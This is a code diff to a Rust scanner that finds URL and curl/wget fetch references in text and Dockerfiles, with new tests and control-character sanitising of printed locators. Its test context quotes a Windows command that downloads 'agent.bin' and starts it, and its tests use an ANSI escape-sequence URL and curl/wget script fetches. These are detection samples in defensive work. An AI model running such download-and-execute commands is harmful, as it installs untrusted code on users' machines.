@@ -7,6 +7,7 @@ use super::found::Found;
 use super::shell::{SEPARATORS, tool_name};
 use super::{Discovery, Lang, UnresolvedFetchCall};
 use crate::fetch::is_http_url;
+use crate::purl::encode_component;
 
 /// Scan text line by line for `http`/`https` URLs (curl/wget targets, a URL in
 /// a variable) and emit a [`RefKind::UrlFetch`] per URL, cited by its line.
@@ -19,7 +20,21 @@ pub(super) fn urls(text: &str, source: &str, out: &mut Found<'_>) {
 
 /// A URL found in text as a locator, its scheme lower-cased: `curl HTTPS://…`
 /// fetches the same resource as `https://…`, and should be the same reference.
+/// Control characters (an escaped one in a JS specifier) are spelled as the
+/// URL parser reads them, tab and newline dropped and the rest encoded, so a
+/// locator printed to a terminal cannot drive it.
 pub(super) fn url_locator(url: &str) -> RefLocator {
+    if url.contains(char::is_control) {
+        let mut plain = String::with_capacity(url.len());
+        for c in url.chars() {
+            match c {
+                '\t' | '\n' | '\r' => {}
+                c if c.is_control() => plain.push_str(&encode_component(&c.to_string())),
+                c => plain.push(c),
+            }
+        }
+        return url_locator(&plain);
+    }
     RefLocator::Url(match url.split_once("://") {
         Some((scheme, rest)) => format!("{}://{rest}", scheme.to_ascii_lowercase()),
         None => url.to_owned(),
@@ -32,10 +47,14 @@ pub(super) fn url_locator(url: &str) -> RefLocator {
 /// cannot appear in one at all: a control character or U+FFFD, which is a
 /// decoded string's mark for bytes that were not text. Without that stop, a
 /// URL in binary data (a protobuf field in a page's base64 blob) ran on into
-/// the fields after it. Each step only moves forward through the text, so a
+/// the fields after it. Each step only moves forward through the text, and a
+/// delimiter found once is kept for every URL glued together before it, so a
 /// scan costs time linear in its length.
 pub(super) fn extract_urls(text: &str) -> impl Iterator<Item = &str> {
     let mut rest = text;
+    // The bytes left of the text at the last delimiter found: that delimiter
+    // is still the next one for a URL starting before it.
+    let mut delimiter_left = usize::MAX;
     std::iter::from_fn(move || {
         loop {
             let start = rest
@@ -54,8 +73,8 @@ pub(super) fn extract_urls(text: &str) -> impl Iterator<Item = &str> {
             // Typographic quotes close a URL as plain ones do: prose and
             // chat-pasted commands wrap one in “…” or ‘…’, and none of them
             // can appear in a URL unescaped.
-            let end = cand
-                .find(|c: char| {
+            let next_delimiter = || {
+                cand.find(|c: char| {
                     c.is_whitespace()
                         || c.is_control()
                         || matches!(
@@ -82,7 +101,16 @@ pub(super) fn extract_urls(text: &str) -> impl Iterator<Item = &str> {
                                 | char::REPLACEMENT_CHARACTER
                         )
                 })
-                .unwrap_or(cand.len());
+                .unwrap_or(cand.len())
+            };
+            let end = match cand.len().checked_sub(delimiter_left) {
+                Some(end) if end > 0 => end,
+                _ => {
+                    let end = next_delimiter();
+                    delimiter_left = cand.len() - end;
+                    end
+                }
+            };
             let end = unglued_end(&cand[..end]);
             rest = &cand[end..];
             let Some(url) = untemplated(&cand[..end]) else {
@@ -211,7 +239,9 @@ pub(super) fn git_refs(text: &str, source: &str, out: &mut Found<'_>) {
             // The git URL runs to whitespace or a shell/source delimiter.
             let end = spec
                 .find(|c: char| {
-                    c.is_whitespace() || matches!(c, '"' | '\'' | '`' | ',' | '(' | ')' | '[' | ']')
+                    c.is_whitespace()
+                        || c.is_control()
+                        || matches!(c, '"' | '\'' | '`' | ',' | '(' | ')' | '[' | ']')
                 })
                 .unwrap_or(spec.len());
             repos.extend(normalize_git_target(&spec[..end]));
@@ -683,33 +713,37 @@ pub(super) fn bare_fetch_urls(text: &str, lang: Lang, out: &mut Found<'_>) {
         // Each invocation's arguments end where the next one begins, so a
         // line of nothing but tool names costs linear time, not quadratic.
         // A target past the next invocation is that invocation's to find.
-        for (n, &(index, tool)) in invocations.iter().enumerate() {
-            let end = invocations
-                .get(n + 1)
-                .map_or(tokens.len(), |&(next, _)| next);
-            let mut targets = tool.targets(command_words(&tokens[index + 1..end]).map(Some));
-            let target = if lang == Lang::Text {
-                // In prose or model templates, only the first positional target
-                // counts and it must include a path (`host.tld/path`), avoiding
-                // English prose ("use curl to fetch ...") and bare filenames
-                // ("curl config.json").
-                match targets.next() {
-                    Some(Target::Word(word))
-                        if word.contains('/') && looks_like_protocolless_url(word) =>
-                    {
-                        Some(word)
+        // They are pushed together, so the line is placed in the file once.
+        let locators = invocations
+            .iter()
+            .enumerate()
+            .filter_map(|(n, &(index, tool))| {
+                let end = invocations
+                    .get(n + 1)
+                    .map_or(tokens.len(), |&(next, _)| next);
+                let mut targets = tool.targets(command_words(&tokens[index + 1..end]).map(Some));
+                let target = if lang == Lang::Text {
+                    // In prose or model templates, only the first positional target
+                    // counts and it must include a path (`host.tld/path`), avoiding
+                    // English prose ("use curl to fetch ...") and bare filenames
+                    // ("curl config.json").
+                    match targets.next() {
+                        Some(Target::Word(word))
+                            if word.contains('/') && looks_like_protocolless_url(word) =>
+                        {
+                            Some(word)
+                        }
+                        _ => None,
                     }
-                    _ => None,
-                }
-            } else {
-                targets.find_map(|target| match target {
-                    Target::Word(word) => looks_like_protocolless_url(word).then_some(word),
-                    Target::Unknown => None,
-                })
-            };
-            let locators = target.map(|target| RefLocator::Url(format!("https://{target}")));
-            out.push(locators, RefKind::UrlFetch, lang.label(), line.trim(), None);
-        }
+                } else {
+                    targets.find_map(|target| match target {
+                        Target::Word(word) => looks_like_protocolless_url(word).then_some(word),
+                        Target::Unknown => None,
+                    })
+                };
+                target.map(|target| RefLocator::Url(format!("https://{target}")))
+            });
+        out.push(locators, RefKind::UrlFetch, lang.label(), line.trim(), None);
     }
 }
 
@@ -1284,5 +1318,34 @@ cmd /c "curl --location --silent cdn78.surge.sh/agent.bin > a.exe && start /b a.
         // Prose mentioning curl and bare filenames without a path must not fire.
         let prose = b"Use curl to download packages from example.com/pkg.tar.gz.\nCheck curl config.json before starting.\n";
         assert!(urls(prose, "notes.txt").is_empty());
+    }
+
+    #[test]
+    fn urls_sharing_a_delimiter_are_each_read_to_their_own_end() {
+        let found = |text| extract_urls(text).collect::<Vec<_>>();
+        assert_eq!(
+            found("http://a.bhttp://c.d/x y http://e.f/g,http://h.i"),
+            ["http://a.b", "http://c.d/x", "http://e.f/g", "http://h.i"]
+        );
+    }
+
+    #[test]
+    fn a_locator_holds_no_control_characters() {
+        assert_eq!(
+            url_locator("https://a.test/\u{1b}[2J\nx"),
+            RefLocator::Url("https://a.test/%1B[2Jx".into())
+        );
+    }
+
+    #[test]
+    fn every_protocolless_target_on_a_line_is_found() {
+        let refs = crate::find::references_in_bytes(
+            b"FROM x\nRUN curl a.test/x.sh; wget b.test/y.sh\n",
+            "Dockerfile",
+        );
+        let refs = crate::find::tests::locators(&refs.references);
+        for want in ["https://a.test/x.sh", "https://b.test/y.sh"] {
+            assert!(refs.iter().any(|r| r.contains(want)), "{want}: {refs:?}");
+        }
     }
 }
